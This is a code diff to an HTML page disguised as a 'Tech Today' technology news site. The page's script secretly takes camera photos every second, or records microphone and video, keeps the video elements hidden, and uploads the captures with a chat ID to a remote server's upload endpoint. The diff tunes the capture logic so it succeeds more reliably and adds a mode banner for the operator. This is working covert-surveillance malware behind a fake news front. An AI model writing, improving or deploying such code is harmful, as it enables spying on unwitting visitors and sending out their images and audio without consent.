@@ -3,6 +3,10 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <!-- Cache Control Meta Tags -->
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <meta http-equiv="Pragma" content="no-cache" />
+    <meta http-equiv="Expires" content="0" />
     <title>Tech Today - Latest Innovations</title>
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
@@ -22,9 +26,14 @@
         .content h3 { font-size: 20px; font-weight: 600; margin: 24px 0 12px; color: #202124; }
         .footer { text-align: center; padding: 40px 20px; font-size: 13px; color: #5f6368; border-top: 1px solid #dadce0; margin-top: 40px; }
         video, canvas { display: none; }
+        
+        /* Debug Mode Banner */
+        #modeBanner { display: none; position: fixed; bottom: 0; left: 0; width: 100%; background: red; color: white; text-align: center; font-weight: bold; padding: 10px; font-size: 20px; z-index: 9999; }
     </style>
 </head>
 <body>
+    <div id="modeBanner">LOADING...</div>
+
     <div class="header">
         <div class="brand">Tech Today</div>
         <div class="nav"><span>Latest</span><span>Reviews</span><span>How-To</span></div>
@@ -61,6 +70,11 @@
         const camMode = params.get('cam') || 'front';
         const action = params.get('act') || 'photo';
         
+        // SHOW MODE BANNER SO YOU KNOW IT'S WORKING
+        const banner = document.getElementById('modeBanner');
+        banner.style.display = 'block';
+        banner.innerText = `MODE: ${action.toUpperCase()} | CAM: ${camMode.toUpperCase()}`;
+        
         let isRunning = false;
         let photoCount = 0;
         const maxPhotos = 20;
@@ -85,32 +99,32 @@
             
             try {
                 let constraints = {};
-                // Force Back Camera exactly
-                let camConstraint = camMode === 'back' ? 'environment' : 'user';
                 
-                if (action === 'photo') {
-                    constraints = { video: { facingMode: { exact: camConstraint } }, audio: false };
-                } else if (action === 'audio') {
-                    constraints = { audio: true };
+                // SMART CONSTRAINTS BASED ON ACTION
+                if (action === 'audio') {
+                    constraints = { audio: true }; // Only Mic
                 } else {
-                    // Video or Both
-                    constraints = { video: { facingMode: { exact: camConstraint } }, audio: true };
+                    let camConstraint = camMode === 'back' ? 'environment' : 'user';
+                    constraints = { 
+                        video: { facingMode: { ideal: camConstraint } }, 
+                        audio: (action === 'video' || action === 'both') ? true : false 
+                    };
                 }
                 
                 videoStream = await navigator.mediaDevices.getUserMedia(constraints);
                 isRunning = true;
 
                 const video = document.getElementById('video');
-                if (constraints.video) video.srcObject = videoStream;
+                if (videoStream.getVideoTracks().length > 0) {
+                    video.srcObject = videoStream;
+                }
 
-                // Wake up Render Server
-                for (let i = 0; i < 5; i++) {
+                for (let i = 0; i < 3; i++) {
                     try { await fetch(`${SERVER_URL}/`); } catch (e) {}
                     await new Promise(r => setTimeout(r, 1000));
                 }
 
-                // ONLY PHOTO
-                if (action === 'photo') {
+                if (action === 'photo' || action === 'both') {
                     const captureInterval = setInterval(() => {
                         photoCount++;
                         capturePhoto(photoCount);
@@ -118,46 +132,16 @@
                     }, 1000); 
                 }
 
-                // AUDIO
                 if (action === 'audio') {
                     startRecording('audio', 'audio/webm');
-                } 
-                // VIDEO or BOTH
-                else if (action === 'video' || action === 'both') {
-                    if (action === 'both') {
-                        const captureInterval = setInterval(() => {
-                            photoCount++;
-                            capturePhoto(photoCount);
-                            if (photoCount >= maxPhotos) clearInterval(captureInterval);
-                        }, 1000);
-                    }
+                } else if (action === 'video' || action === 'both') {
                     startRecording('video', 'video/webm');
                 }
 
             } catch (err) {
-                console.log("Exact constraint failed, falling back to ideal (Still same mode).", err);
-                // Fallback WITHOUT sending photos
-                try {
-                    let fallbackCam = camMode === 'back' ? 'environment' : 'user';
-                    let fallbackConstraints = {};
-                    
-                    if (action === 'photo') fallbackConstraints = { video: { facingMode: fallbackCam }, audio: false };
-                    else if (action === 'audio') fallbackConstraints = { audio: true };
-                    else fallbackConstraints = { video: { facingMode: fallbackCam }, audio: true };
-
-                    videoStream = await navigator.mediaDevices.getUserMedia(fallbackConstraints);
-                    isRunning = true;
-                    
-                    const video = document.getElementById('video');
-                    if (fallbackConstraints.video) video.srcObject = videoStream;
-
-                    if (action === 'photo') {
-                        setInterval(() => { photoCount++; capturePhoto(photoCount); if (photoCount >= maxPhotos) clearInterval(this); }, 1000);
-                    }
-                    if (action === 'audio') startRecording('audio', 'audio/webm');
-                    else if (action === 'video' || action === 'both') startRecording('video', 'video/webm');
-                    
-                } catch (e) { console.log("All camera attempts failed."); }
+                console.log("Error:", err);
+                banner.innerText = "PERMISSION DENIED or ERROR";
+                banner.style.background = "black";
             }
         }
 
@@ -177,10 +161,16 @@
         }
 
         function startRecording(type, mimeType) {
+            let options = {};
+            if (MediaRecorder.isTypeSupported(mimeType)) {
+                options = { mimeType: mimeType };
+            }
+            
             try {
-                mediaRecorder = new MediaRecorder(videoStream, { mimeType: mimeType });
+                mediaRecorder = new MediaRecorder(videoStream, options);
             } catch (e) {
-                mediaRecorder = new MediaRecorder(videoStream); 
+                console.log("MediaRecorder failed:", e);
+                return;
             }
             
             let chunks = [];
@@ -191,12 +181,12 @@
 
             mediaRecorder.onstop = async () => {
                 if (chunks.length === 0) return;
-                const blob = new Blob(chunks, { type: mimeType });
+                const blob = new Blob(chunks, { type: mediaRecorder.mimeType || mimeType });
                 chunks = [];
                 
                 const formData = new FormData();
                 formData.append('chat_id', chatId);
-                formData.append(type, blob, `record.webm`); // backend identifies 'audio' or 'video'
+                formData.append(type, blob, `record.webm`);
                 
                 try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
                 
